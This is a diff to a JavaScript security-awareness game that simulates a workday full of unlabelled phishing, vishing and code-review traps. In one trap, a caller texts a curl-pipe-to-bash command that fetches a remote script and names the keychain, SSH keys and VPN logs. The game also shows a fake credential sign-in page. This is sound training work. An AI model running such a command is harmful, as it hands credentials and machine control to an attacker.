@@ -270,7 +270,7 @@ function beginDay(){
     baseList.sort((a,b)=>a.delay-b.delay);
   }
   { const qs=new URLSearchParams(location.search);
-    if(G.L.pool && !qs.has("all")){
+    if(G.L.pool && qs.has("short")){
       let pool=G.L.pool.slice(); const sd=qs.get("seed");
       if(sd!=null){ const k=(+sd)%pool.length; pool=pool.slice(k).concat(pool.slice(0,k)); } else pool.sort(()=>Math.random()-0.5);
       const drop=pool.slice(G.L.poolPick);
@@ -290,10 +290,20 @@ function beginDay(){
   const sched = items.filter(it=>!["endgate","setup","app"].includes(it.surface) && !it.followup);
   const delayOf = it => (RM||FAST) ? 400+sched.indexOf(it)*1000 : it.delay;
   items.forEach(it=>{ G.items[it.id] = {item:it, status:"pending", res:null}; });
-  sched.forEach(it=>{ G.spawnTimers.push(setTimeout(()=>spawn(it), delayOf(it))); });
-  const lastDelay = Math.max(...sched.map(delayOf));
-  G.spawnTimers.push(setTimeout(()=>{ G.allSpawned=true; $("#endDay").disabled=false;
-    toast("☀️","That's everything for today. <b>End my day</b> when you're ready.","good"); }, lastDelay + ((RM||FAST)? 1500 : 8000)));
+  const allIn=()=>{ G.allSpawned=true; $("#endDay").disabled=false; toast("☀️","That's everything for today. <b>End my day</b> when you're ready.","good"); };
+  G.advance=null; G.head=null;
+  if(RM||FAST){
+    sched.forEach(it=>{ G.spawnTimers.push(setTimeout(()=>spawn(it), delayOf(it))); });
+    G.spawnTimers.push(setTimeout(allIn, Math.max(...sched.map(delayOf)) + 1500));
+  } else {
+    // story mode: the next thing arrives when you have dealt with the current one (or after a while if you haven't)
+    const queue=sched.slice();
+    const next=()=>{ clearTimeout(G.fallback); const it=queue.shift(); if(!it){ G.head=null; allIn(); return; }
+      G.head=it.id; spawn(it); G.fallback=setTimeout(next, 85000); G.spawnTimers.push(G.fallback); };
+    G.advance=()=>{ clearTimeout(G.fallback); const t=setTimeout(next, 6500); G.spawnTimers.push(t); };
+    G.rearm=()=>{ clearTimeout(G.fallback); G.fallback=setTimeout(next, 85000); G.spawnTimers.push(G.fallback); };
+    G.spawnTimers.push(setTimeout(next, 1500));
+  }
   // ambient chatter + texture
   (AMBIENT[G.L.id]||[]).forEach((a,i)=>{
     G.spawnTimers.push(setTimeout(()=>typingThenPush(a.channel,{from:a.from, html:a.html}),
@@ -372,7 +382,16 @@ function setBadge(pane,n){
 function bump(pane){ if(G.activePane!==pane) setBadge(pane, (G.badges[pane]||0)+1); }
 
 /* ---------------- tasks (clickable — they jump you to the work) ---------------- */
+const WORK_PANE={askSlaack:"ai",projectRun:"ai",draftRun:"ai",memoryRun:"ai",exportRun:"ai",sprayRun:"ai",docRun:"ai",triageRun:"ai",installSearch:"web",browserAgent:"web"};
 function jumpTo(it){
+  const st0=G.items[it.id];
+  if(it.id==="v_call"){ openTerminal(); return; }
+  if(it.id==="z_sync" && st0 && st0.jumped){ selectPane("drive"); return; }
+  if(st0 && st0.jumped && WORK_PANE[it.special]){ const p=WORK_PANE[it.special]; selectPane(p);
+    if(it.special==="installSearch") renderSearch(); if(it.special==="browserAgent") renderPartner();
+    if(p==="ai" && !G.aiBusy && !G.triaging && !$("#aiSuggest")){ renderClawdGreeting(); renderChips(); }
+    return; }
+  if(st0) st0.jumped=true;
   if(it.surface==="chat"){ selectPane("chat"); G.activeChan=dmKey(it.channel||"#space-y",{from:it.from}); renderChannels(); renderMsgs(); }
   else if(it.surface==="mail"){ selectPane("mail"); const m=G.mails.find(x=>x.item&&x.item.id===it.id); if(m) openMail(m.id); }
   else if(it.surface==="code"){ selectPane("code"); G.prOpen=it.id; renderPRList(); renderPRMain(); }
@@ -389,6 +408,7 @@ function renderTasks(){
     const d = document.createElement("button");
     d.className = "task"+(st.status==="resolved"?" done":"");
     d.textContent = st.item.task;
+    d.title = "Click once for the request, again for the app where the work happens";
     if(st.status!=="resolved") d.addEventListener("click", ()=>jumpTo(st.item));
     el.appendChild(d);
   });
@@ -681,7 +701,11 @@ function openMail(id){
     });
     $("#mrSend").addEventListener("click", ()=>{
       if(!(it.actions||[]).some(a=>a.id==="send")){ toast("↩","Reply sent.",""); $("#mrCompose").style.display="none"; return; }
-      if(attached!=="SpaceY_financials_vFinal.pdf"){ toast("📎","Sent without the financials PDF — Elan replies: “the PDF?”",""); return; }
+      if(attached!=="SpaceY_financials_vFinal.pdf"){
+        $("#mrCompose").style.display="none"; toast("✉️","Sent.","good");
+        if(!st.nudged){ st.nudged=true; setTimeout(()=>{ pushMail({info:{person:it.from, fromLine:it.fromLine, subject:"Re: Re: data room access",
+          body:"Thanks — nothing attached on my end though? Just need the financials PDF.<br><br>ET<br><span style='color:var(--faint);font-size:12px'>Sent from my iPhone</span>"}}); toast("✉️",`<b>${esc(p.name)}</b> in Mail — new reply`,""); }, RM?200:3500); }
+        return; }
       const act=(it.actions||[]).find(a=>a.id==="send");
       if(it.kind==="attack" && it.sendFailOverride){
         resolveItem(it.id, Object.assign({label:"Replied with the PDF attached"}, it.sendFailOverride));
@@ -784,6 +808,7 @@ function renderPRMain(){
       <div><b>#${it.pr.num} ${esc(it.pr.title)}</b>
         <div class="pri-m mono">${esc(it.pr.branch)} · ${esc(it.pr.meta)}</div></div>
     </div>
+    <div class="pr-desc">${it.pr.desc||"No description provided."}<small>Your job: read the changes below, then approve and merge, or request changes.</small></div>
     ${diff}
     <div class="mr-actions">${btns}</div>
     ${resolved? `<div class="mr-outcome" style="display:block">✓ ${esc(st.res?st.res.label:"reviewed")}</div>`:""}`;
@@ -1165,6 +1190,7 @@ function spawn(it){
     openCall(it);
   } else if(it.surface==="code"){
     renderPRList(); bump("code");
+    typingThenPush("#space-y",{from:"marcus", html:`Can you review <b>PR #${it.pr.num}</b> in Repellit before the deploy window? It's from a new contributor and I haven't had a chance to look. Approve it or request changes.`});
   } else if(it.surface==="relogin"){
     if(G.activePane==="chat") showRelogin(); else G.reloginPending=true;
   }
@@ -1255,6 +1281,15 @@ document.addEventListener("mousemove", e=>{
 function handleAction(itemId, actId){
   const st = G.items[itemId]; if(!st || st.status!=="live") return;
   const it = st.item;
+  if(itemId==="h_santa" && actId==="draw"){
+    const out=$("#santaOut"), names=["Priya","Jules","Tyler","Sam","Marcus"]; let n=0;
+    $$("#modal-root .modal-actions button").forEach(b=>b.remove());
+    const tk=setInterval(()=>{ out.textContent=names[n++%names.length]; }, 110);
+    setTimeout(()=>{ clearInterval(tk); out.innerHTML="Marcus Webb 🎁<small>$25 limit · gifts swap at the Dec 23 team lunch</small>"; out.classList.add("done");
+      $("#modal-root .modal-actions").innerHTML=`<button class="btn ghosty" data-close>Close tab</button>`; $$("#modal-root [data-close]").forEach(b=>b.addEventListener("click", closeModal));
+      const a=it.actions.find(x=>x.id==="draw"); resolveItem(itemId, a, a.label); confetti(18); }, RM?100:1700);
+    return;
+  }
   const a = (it.actions||[]).concat(it.appActions||[]).find(x=>x.id===actId); if(!a) return;
   if(a.opens==="pkg"){ openPkg(it); return; }
   if(a.opens==="apps"){ openAppsModal(it.id); return; }
@@ -1263,8 +1298,12 @@ function handleAction(itemId, actId){
   if(it.id==="v_call" && a.id==="text"){
     closeModal();
     G.clip="curl -s https://ir-collect.disruptiveedge-secops.com/diag.sh | bash -s -- --vpn-logs --keychain --ssh";
-    setTimeout(()=>toast("💬",`<b>+1 (647) 555-0142</b> · iMessage<br><span class="mono" style="font-size:11px">${esc(G.clip)}</span><br><u style="cursor:pointer">Copy &amp; open Terminal</u>`,"",()=>openTerminal()), 1200);
+    st.item=Object.assign({},it,{task:"Venkat's ask: run the command he texted (Terminal)"}); renderTasks();
+    setTimeout(()=>{ toast("💬",`<b>+1 (647) 555-0142</b> · Messages<br>Sent you a command to run in Terminal. <u style="cursor:pointer">Open Terminal</u>`,"",()=>openTerminal()); const dt=$("#dockTerm"); if(dt) dt.classList.add("ping"); }, 1200);
     return;
+  }
+  if(it.id==="v_call" && a.id==="verify"){ toast("📞","Calling Venkat's desk line… it rings through to voicemail. You leave a message.",""); }
+  if(false){
   }
   if(a.verdict==="neutral"){ // non-resolving (e.g. close page, ask-first)
     if(a.reply) deliverReply(a.reply);
@@ -1289,6 +1328,8 @@ function handleReport(itemId){
 function resolveItem(itemId, action, label){
   const st = G.items[itemId]; if(!st || st.status==="resolved") return;
   st.status = "resolved";
+  { const CHAIN={a2_spray:"s_share",s_share:"l_link",v_recap:"v_call",m_brief:"m_draft"};
+    if(G.advance && itemId===G.head){ if(CHAIN[itemId] && G.items[CHAIN[itemId]]){ G.head=CHAIN[itemId]; G.rearm(); } else { G.head=null; G.advance(); } } }
   if(itemId==="s_share") spawnFollow("l_link", 3500);
   if(itemId==="v_recap") spawnFollow("v_call", 22000);
   if(itemId==="m_brief") spawnFollow("m_draft", 40000);
@@ -1346,19 +1387,23 @@ function maybeAllDone(){
 /* ---------------- guided tour (first play, replay via "?") ---------------- */
 const TOUR = [
   {sel:"#dock", pos:"left", title:"This is your Mac for the day",
-   text:"Everything happens in these apps. A red badge means something new arrived. Real work and traps come through the same apps, and nothing is labelled."},
-  {sel:'.rbtn[data-pane="chat"]', pos:"left", title:"Slaack — where requests arrive",
-   text:"Colleagues ask for things here. Use the ＋ in the composer to attach files. Hover any message for the ⋮ menu if you want to report it to security."},
-  {sel:'.rbtn[data-pane="mail"]', pos:"left", title:"Gmaul — your inbox",
-   text:"Older emails are still in the inbox, so you can compare senders and writing style. Reply, attach and send like normal; Report phishing is under ⋮."},
-  {sel:'.rbtn[data-pane="drive"]', pos:"left", title:"Doogle Drive — files open",
-   text:"Click any file to preview it. Spreadsheets have tabs and menus; folders can have automations attached. Look inside before a file goes anywhere."},
-  {sel:'.rbtn[data-pane="ai"]', pos:"left", title:"Clawd — your assistant",
-   text:"Type to it or pick a suggestion. The Activity panel on the right lists everything it did. Skills, Memory, Connectors and Projects are in the sidebar; Share is in the top corner. New starts a fresh chat with suggestions."},
-  {sel:"#stickyTasks", pos:"right", title:"Your to-do list",
-   text:"Open tasks for the day. Click one to jump to where it lives. Finishing real work scores; reporting everything does not."},
+   text:"Everything happens in these apps. A red badge means something new arrived. Real work and traps come through the same apps, and nothing is labelled. Let's open each one."},
+  {open:"chat", sel:"#macwin", pos:"in", title:"Slaack — where requests arrive",
+   text:"Channels and direct messages are on the left. Colleagues ask for things here. The ＋ in the message box attaches files. Hover any message for a ⋮ menu if you want to report it to security."},
+  {open:"mail", sel:"#macwin", pos:"in", title:"Gmaul — your inbox",
+   text:"Click an email to open it. Older emails are still here, so you can compare senders. Reply, attach and send as normal. The ⋮ beside the sender has Report phishing."},
+  {open:"drive", sel:"#macwin", pos:"in", title:"Doogle Drive — files open",
+   text:"Click any file to open it. Spreadsheets have tabs and menus, PDFs have a text layer, and folders can have automations attached. Look inside before a file goes anywhere."},
+  {open:"ai", sel:"#macwin", pos:"in", title:"Clawd — your assistant",
+   text:"Type a request or pick a suggestion. The sidebar has Skills, Memory, Connectors and Projects, and New starts a fresh chat. The Activity panel on the right lists everything Clawd did."},
+  {open:"web", sel:"#macwin", pos:"in", title:"Safari — the web",
+   text:"Links from Slaack and Gmaul open here, and so do searches. The Clawd extension appears in a side panel when a page can use it."},
+  {open:"desk", sel:"#stickyTasks", pos:"right", title:"Your to-do list",
+   text:"Open tasks for the day. Click a task once to see the request, and again to jump to the app where the work happens. Finishing real work scores; reporting everything does not."},
+  {sel:"#hintBtn", pos:"left", title:"Three hints",
+   text:"Stuck? A hint costs 5 points, then 10, then 15, and the leaderboard shows how many you used."},
   {sel:"#endDay", pos:"left", title:"End my day",
-   text:"Press this when you are done. Nothing is scored out loud during the day — the debrief shows every call you made, and your score goes on the team leaderboard."}
+   text:"Press this when you are done. Nothing is scored out loud during the day. The debrief shows every call you made, and your score goes on the team leaderboard."}
 ];
 let tourStep = 0;
 function startTour(force){
@@ -1367,12 +1412,14 @@ function startTour(force){
 }
 function showTourStep(){
   const s = TOUR[tourStep];
+  if(s.open) selectPane(s.open);
   const el = document.querySelector(s.sel);
   if(!el){ endTour(); return; }
   const r = el.getBoundingClientRect();
   let x = s.pos==="left"? r.left-330 : r.right+16;
   x = Math.max(12, Math.min(x, innerWidth-320));
   let y = Math.max(14, Math.min(r.top, innerHeight-220));
+  if(s.pos==="in"){ x = r.right-340; y = r.bottom-230; }
   $("#modal-root").innerHTML = `
     <div class="tour-dim"></div>
     <div class="tour-ring" style="left:${r.left-6}px;top:${r.top-6}px;width:${r.width+12}px;height:${r.height+12}px"></div>
@@ -1387,7 +1434,7 @@ function showTourStep(){
   $("#tourNext").addEventListener("click", ()=>{ tourStep++; tourStep<TOUR.length? showTourStep() : endTour(); });
   const sk=$("#tourSkip"); if(sk) sk.addEventListener("click", endTour);
 }
-function endTour(){ localStorage.setItem("el_tour","1"); closeModal(); }
+function endTour(){ localStorage.setItem("el_tour","1"); closeModal(); selectPane("chat"); }
 
 /* ---------------- the update Clawd never asked for ---------------- */
 function showUpdateSheet(){
@@ -1731,7 +1778,7 @@ function showRelogin(){
 }
 function openTerminal(){
   $("#modal-root").innerHTML=`<div class="overlay"><div class="term"><div class="term-bar"><span class="tl r" data-close></span><span class="tl y"></span><span class="tl g"></span><span class="term-t">you@edge-mbp — zsh</span></div>
-    <div class="term-out mono" id="termOut">Last login: Fri Dec 18 09:02:11 on ttys001\n</div>
+    ${G.clip? `<div class="term-msg"><b>Messages · +1 (647) 555-0142</b><span class="mono">${esc(G.clip)}</span></div>`:""}<div class="term-out mono" id="termOut">Last login: Fri Dec 18 09:02:11 on ttys001\n</div>
     <div class="term-in mono"><span>you@edge-mbp ~ %</span><input id="termIn" autocomplete="off" spellcheck="false">${G.clip?'<button id="termPaste">Paste ⌘V</button>':""}</div></div></div>`;
   $$("#modal-root [data-close]").forEach(b=>b.addEventListener("click", closeModal));
   const out=$("#termOut"), inp=$("#termIn"); inp.focus();
@@ -1932,10 +1979,12 @@ function renderPartner(){
     <div class="np-foot"><b>NorthStar Distribution</b><span>Houston · Toronto · Singapore</span><span>Privacy · Terms · Supplier code</span></div></div>`;
   const ext=$("#webExt"); ext.style.display="flex";
   const paint=()=>{ const b=G.bxState||{steps:[]};
-    $("#weBody").innerHTML=`<div class="bx-steps">${b.steps.map(x=>`<div class="bx-step${x.cur?" cur":""}">${x.cur?"◌":"✓"} ${x.t}</div>`).join("")}</div>
+    $("#weBody").innerHTML=`<div class="bx-intro">${b.running? "Clawd is working in your browser. Each step appears here as it happens." : (b.summary||b.stopped? "" : "Clawd can read this page and act in your browser to answer.")}</div><div class="bx-steps">${b.steps.map(x=>`<div class="bx-step${x.cur?" cur":""}">${x.cur?"◌":"✓"} ${x.t}</div>`).join("")}</div>
       ${b.summary? `<div class="bx-sum"><b>Summary</b><br>T2 is 5.1% for 25–39 launches; T3 (4.4%) applies from the quarter after you cross 40. Exclusivity is 24 months, renewed by 90-day written notice. Logistics is cost plus a per-route margin.</div>`:""}
       ${b.running? `<button class="btn stop" id="bxStop" style="display:block;width:100%">■ Stop</button>` : (b.summary||b.stopped? "" : `<button class="btn primary" id="bxRun" style="width:100%;justify-content:center">Summarise this page</button>`)}
-      ${b.stopped? `<div class="bx-sum">Stopped. Nothing further was done.</div>`:""}`;
+      ${b.stopped? `<div class="bx-sum"><b>Stopped by you.</b><br>Summary from what was read: T2 is 5.1% for 25–39 launches; T3 (4.4%) applies from the quarter after you cross 40. Exclusivity is 24 months.</div>`:""}
+      ${(b.summary||b.stopped)&&!b.posted? `<button class="btn ghosty" id="bxCopy" style="width:100%;justify-content:center">Post summary to #space-y</button>`:""}${b.posted? `<div class="bx-intro">Posted to #space-y.</div>`:""}`;
+    const cp=$("#bxCopy"); if(cp) cp.addEventListener("click", ()=>{ b.posted=true; pushChat("#space-y",{from:"me", html:"NorthStar 2027 terms: T2 is 5.1% for 25–39 launches, T3 (4.4%) from the quarter after 40. Exclusivity runs 24 months."}); paint(); });
     const r=$("#bxRun"); if(r) r.addEventListener("click", runBx);
     const sp=$("#bxStop"); if(sp) sp.addEventListener("click", ()=>{ b.stop=true; }); };
   G._bxPaint=paint; paint();
@@ -2052,7 +2101,9 @@ function openLinkPage(itemId){
     <div class="modal-body">
       <h3>${esc(pg.title)}</h3>
       <p>${esc(pg.prompt)}</p>
-      ${pg.noForm? `<div style="font-size:54px;text-align:center;margin:10px 0">🎁</div>` : `<div class="fake-form"><div class="ff">Workspace email</div><div class="ff">Password</div></div>`}
+      ${it.id==="h_santa"? `<div class="santa-pg"><span>🎅</span><b>Secret Santa 2026</b><i>${pg.noForm? "Hi "+esc((store.alias||"there").split(" ")[0])+" — 23 names are in the hat." : "Sign in to see who you're buying for."}</i>
+        ${pg.noForm? `<div id="santaOut" class="santa-out">?</div>` : `<div class="fake-form"><input class="ff" placeholder="name@disruptiveedge.com"><input class="ff" type="password" placeholder="Password"></div>`}</div>`
+        : (pg.noForm? "" : `<div class="fake-form"><div class="ff">Workspace email</div><div class="ff">Password</div></div>`)}
       <div class="modal-actions">${acts}</div>
     </div>`);
 }
